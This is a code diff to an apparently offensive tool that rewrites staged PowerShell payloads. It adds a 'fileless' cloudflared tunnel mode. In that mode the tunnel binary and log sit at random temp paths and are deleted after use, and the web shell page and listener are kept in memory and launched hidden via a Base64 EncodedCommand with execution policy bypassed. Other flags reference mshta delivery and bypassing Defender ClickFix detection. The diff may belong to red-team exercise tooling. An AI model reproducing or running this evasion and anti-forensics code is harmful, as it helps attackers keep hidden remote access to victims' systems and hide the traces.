@@ -66,6 +66,7 @@ _weapon_flags = {
     'mitigation': False, # Block non-Microsoft DLL loads (ProcessSignaturePolicy)
     'lolbin': False,     # Serve stage1 as HTA; clipboard command becomes mshta
     'defender': False,   # JScript loader: bypass Defender ClickFix detection
+    'fileless': False,   # Cloudflared: temp-path binary + in-memory scripts, no disk artifacts
 }
 
 # Legacy level accessor for backward compat (read-only summary)
@@ -753,6 +754,81 @@ def _weapon_body_transforms(text):
     return text
 
 
+def _fileless_cloudflared_transform(text, filepath):
+    """Rewrite a cloudflared install.ps1 to minimize disk artifacts.
+
+    - Binary downloads to a random temp path and is deleted after the process starts
+    - Tunnel log goes to a random temp file and is deleted after URL is scraped
+    - Web shell: HTML and listener script stay in-memory (no diag-page.html / diag-svc.ps1)
+    """
+    if not _weapon_flags['fileless']:
+        return text
+    name = filepath.name if hasattr(filepath, 'name') else str(filepath)
+    parent = str(filepath.parent.name) if hasattr(filepath, 'parent') else ''
+    if 'cloudflared' not in parent:
+        return text
+
+    # --- Binary: random temp path instead of %PUBLIC% ---
+    text = text.replace(
+        '$File  = "$env:PUBLIC\\cloudflared.exe"',
+        "$File  = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
+    )
+
+    # --- Tunnel log: random temp path instead of %PUBLIC% ---
+    text = text.replace(
+        '$LogFile = "$env:PUBLIC\\cloudflared-tunnel.log"',
+        "$LogFile = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.log')",
+    )
+
+    # --- Delete binary after process starts (the running process keeps it mapped) ---
+    text = text.replace(
+        "Add-Content $Log \"$(Get-Date -f s)  launched $Desc\"",
+        "Add-Content $Log \"$(Get-Date -f s)  launched $Desc\"\n"
+        "Start-Sleep -Seconds 2; Remove-Item $File -ErrorAction SilentlyContinue",
+    )
+
+    # --- Delete tunnel log after URL is scraped ---
+    text = text.replace(
+        "if ($TunnelUrl) {",
+        "Remove-Item $LogFile -ErrorAction SilentlyContinue\nif ($TunnelUrl) {",
+    )
+
+    # --- Web shell: in-memory listener instead of disk files ---
+    if 'webshell' in parent:
+        # Don't write HTML to disk — keep it in memory
+        text = text.replace(
+            'Set-Content -Path $HtmlPath -Value $HtmlContent -Encoding UTF8\n'
+            'Add-Content $Log "$(Get-Date -f s)  wrote web shell page"',
+            'Add-Content $Log "$(Get-Date -f s)  web shell page kept in memory"',
+        )
+
+        # Listener reads HTML from env var instead of a file
+        text = text.replace(
+            "$html = [IO.File]::ReadAllText($htmlFile)",
+            "$html = $env:_SHELL_HTML",
+        )
+
+        # Don't write listener script to disk; launch via EncodedCommand
+        text = text.replace(
+            'Set-Content -Path $ShellPath -Value $ShellContent -Encoding UTF8\n'
+            'Add-Content $Log "$(Get-Date -f s)  wrote web shell listener"',
+            'Add-Content $Log "$(Get-Date -f s)  web shell listener kept in memory"',
+        )
+
+        # Set the HTML env var and launch via EncodedCommand instead of -File
+        text = text.replace(
+            "Beacon 'cloudflared-shell-launch'\n"
+            'Start-Process powershell -ArgumentList "-ExecutionPolicy Bypass -WindowStyle Hidden -File `"$ShellPath`"" -WindowStyle Hidden',
+            "$env:_SHELL_HTML = $HtmlContent\n"
+            "Beacon 'cloudflared-shell-launch'\n"
+            "$ShellBytes = [Text.Encoding]::Unicode.GetBytes($ShellContent)\n"
+            "$ShellEnc = [Convert]::ToBase64String($ShellBytes)\n"
+            'Start-Process powershell -ArgumentList "-ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand $ShellEnc" -WindowStyle Hidden',
+        )
+
+    return text
+
+
 _STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
 _LOADER_JS_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/loader\.js)""")
@@ -883,6 +959,7 @@ def _apply_all_transforms():
         if not orig.exists():
             orig.write_text(ps1.read_text())
         source = orig.read_text()
+        source = _fileless_cloudflared_transform(source, ps1)
         source = _weapon_body_transforms(source)
         source = _evasion_body_transforms(source)
         header = _weapon_header() + _evasion_header()
